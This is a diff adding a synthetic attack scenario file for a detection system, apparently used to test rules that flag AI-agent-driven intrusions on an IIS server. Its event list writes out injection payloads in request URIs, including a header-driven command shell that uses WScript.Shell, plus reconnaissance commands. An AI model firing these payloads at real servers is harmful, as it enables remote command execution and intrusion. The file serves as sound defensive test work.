@@ -1,0 +1,76 @@
+# Synthetic scenario: an agent that only ever sends a current browser user agent (as Cafe Security / ARTEX v0.3.30+
+# builds and most NemesIIS sources in observed intrusions did). UA-based logic must not be needed: AIA-13 must NOT fire,
+# while tempo, exploit shape, header shell and the EDR marker rule still catch it.
+id: atk09_browser_ua_agent
+kind: attack
+title: Agent with a browser user agent only - exploit shapes at 1-2 s, X-Cmd header shell, marker token; no tool UA anywhere
+provenance:
+  - 'observed intrusion pattern (generalised, synthetic)'
+  - 'prior research: ARTEX research (browser UAs in Cafe Security v0.3.30+)'
+seed: 909
+domain: corp.example.org
+assets:
+  - {host: web07, ip: 192.0.2.16, site: library.example.org, class: B, role: iis, os: WindowsServer2019}
+actors:
+  agent: 203.0.113.91
+events:
+  - t: 0
+    type: web_request
+    src: agent
+    method: GET
+    uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.Headers(“X-Marker”)=“${hex:8}” End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.${build}_none_x/default.aspx/'
+    step: '${sp}'
+    query: x
+    status: '${st}'
+    ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+    referer: 'https://library.example.org/'
+    repeat: 12
+    every: 1.5
+    jitter: 0.5
+    vary:
+      build: ['15713.0', '15744.0', '15920.100', '15552.0', '15000.0', '15100.0', '15200.0', '15300.0', '15400.0', '15500.0', '15600.0', '15806.0']
+      st: [404, 404, 404, 404, 404, 404, 404, 404, 404, 404, 404, 200]
+      sp: [FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, VERIFY]
+  - t: 20
+    type: web_request
+    src: agent
+    method: GET
+    uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim q=HttpContext.Current.Request.Headers(“X-Cmd”) Dim o=CreateObject(“WScript.Shell”).Exec(“cmd /c ” + q) HttpContext.Current.Response.Write(o.StdOut.ReadAll()) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/'
+    query: x
+    status: 200
+    ua: 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+    headers: {X-Cmd: '${c}'}
+    bytes: 900
+    repeat: 5
+    every: 1.8
+    jitter: 0.4
+    vary:
+      c: ['echo __AGT_START__ & whoami & echo __AGT_DONE__', 'echo __AGT_START__ & hostname & echo __AGT_DONE__', 'echo __AGT_START__ & ipconfig /all & echo __AGT_DONE__', 'echo __AGT_START__ & net localgroup administrators & echo __AGT_DONE__', 'echo __AGT_START__ & tasklist & echo __AGT_DONE__']
+  - {t: 20.2, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd /c echo __AGT_START__ & whoami & echo __AGT_DONE__', step: VERIFY}
+  - {t: 22.0, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd /c echo __AGT_START__ & hostname & echo __AGT_DONE__', step: VERIFY}
+  - {t: 23.8, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd /c echo __AGT_START__ & ipconfig /all & echo __AGT_DONE__', step: RECON}
+  - {t: 25.6, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd /c echo __AGT_START__ & net localgroup administrators & echo __AGT_DONE__', step: RECON}
+  - {t: 27.4, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd /c echo __AGT_START__ & tasklist & echo __AGT_DONE__', step: RECON}
+expected:
+  aia:
+    - {id: AIA-01, confidence: Medium, via: [edr]}
+    - {id: AIA-05, confidence: High, via: [web]}
+    - {id: AIA-07, confidence: Medium, via: [web]}
+    # 2026-12-13 (host kill chain): the build-enumeration probes are FINGERPRINT against this host; FINGERPRINT + VERIFY
+    # (whoami) + RECON (ipconfig) = AIA-SEQ High at the RECON step where web logs join the sequence (class B: no isolation)
+    - {id: AIA-SEQ, confidence: High, via: [web], strict: true}
+  seq_high: {host: web07, at: 23.8, tolerance: 1, via: [web]}
+  # 2026-12-13 (SPEC "High = sequence"): marker / whoami / hostname = VERIFY, ipconfig / net / tasklist = RECON: on the
+  # EDR-only platforms two distinct steps -> Medium, no AIA-SEQ there (they cannot see FINGERPRINT)
+  not_expected: [AIA-13]
+  forbid_actions: [isolate, quarantine]
+  tempo_booster: true
+  score_band: likely
+  top_confidence: High
+  target_class: B
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
